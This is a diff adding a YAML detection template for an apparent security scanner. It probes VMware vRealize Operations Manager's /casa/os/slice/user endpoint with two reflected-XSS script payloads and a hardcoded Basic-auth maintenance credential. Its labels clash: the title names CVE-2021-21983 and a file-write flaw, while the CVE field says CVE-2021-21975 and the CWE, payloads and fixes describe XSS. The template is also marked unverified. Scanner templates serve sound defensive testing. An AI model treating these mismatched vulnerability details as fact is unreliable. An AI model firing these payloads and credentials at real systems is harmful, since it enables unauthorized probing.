@@ -1,0 +1,71 @@
+Id:
+VulnIde: 'vuln-Tss-21063'
+Name: 'CVE-2021-21983-VMware vRealize Operations Manager 文件写入漏洞（CVE-2021-21975）'
+CVEId: 'CVE-2021-21975'
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: PUT
+    Url: '/casa/os/slice/user?q=$payload'
+    Headers: |-
+      Authorization: Basic bWFpbnRlbmFuY2VBZG1pbjpTZzVzUW1ZODJLb0NZZ1dFdi9Ia0JMeGE=
+      Content-Type: application/json
+    Payloads:
+      - '"><script>alert(tss219752)</script>'
+      - '"><script>alert(tss219754)</script>'
+    PayloadVar: payload
+    Remark: '同 URL 结构多参数变体合并（2 个 payload 枚举，命中即停）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      tss219752
+      tss219754
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-79'
+CvssScore: '6.1'
+CvssVector: ""
+AffectedProducts: '多参数变体合并模板（成员见合并报告）'
+Description: |-
+  【合并说明】本模板由 2 个"同请求结构、不同参数值"的语料模板合并而来，共用请求路径 /casa/os/slice/user，参数值差异以 Payloads 枚举（$payload 变量）多轮请求，命中即停。
+  【原始成员】
+  - vuln-cve-2021-21975-2.yaml | CVE-2021-21983-VMware vRealize Operations Manager 
+  - vuln-cve-2021-21975-4.yaml | CVE-2021-21983-VMware vRealize Operations Manager 
+  
+  【语料来源】xsssql 合并优化（合并报告见 merge_report.json）
+Solution: |-
+  对所有输出做 HTML 上下文编码；对富文本用白名单过滤；配置 CSP 降低 XSS 影响。
+AddTime: 2026-11-15T00:00:00+08:00
+References: |-
+  https://nvd.nist.gov/vuln/detail/CVE-2021-21975 https://github.com/murataydemir/CVE-2021-21975
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2021-21983-VMware vRealize Operations Manager 文件写入漏洞（CVE-2021-21975）
+    Description: |
+      【合并说明】本模板由 2 个"同请求结构、不同参数值"的语料模板合并而来，共用请求路径 /casa/os/slice/user，参数值差异以 Payloads 枚举（$payload 变量）多轮请求，命中即停。
+      【原始成员】
+      - vuln-cve-2021-21975-2.yaml | CVE-2021-21983-VMware vRealize Operations Manager 
+      - vuln-cve-2021-21975-4.yaml | CVE-2021-21983-VMware vRealize Operations Manager 
+      
+      【语料来源】xsssql 合并优化（合并报告见 merge_report.json）
+      【判定依据】响应体命中 MatchRules 特征组合（见判定规则留痕）即判定存在漏洞。
+    Solution: |
+      对所有输出做 HTML 上下文编码；对富文本用白名单过滤；配置 CSP 降低 XSS 影响。
+    AffectedProducts: 多参数变体合并模板
+  en:
+    Name: Merged parameter-variant template (x2)
+    Description: |
+      Merged from 2 corpus templates sharing the same request structure with different parameter values; parameter differences are enumerated via Payloads ($payload), stop on hit.
+    Solution: |
+      Upgrade and harden the affected component.
+    AffectedProducts: ""
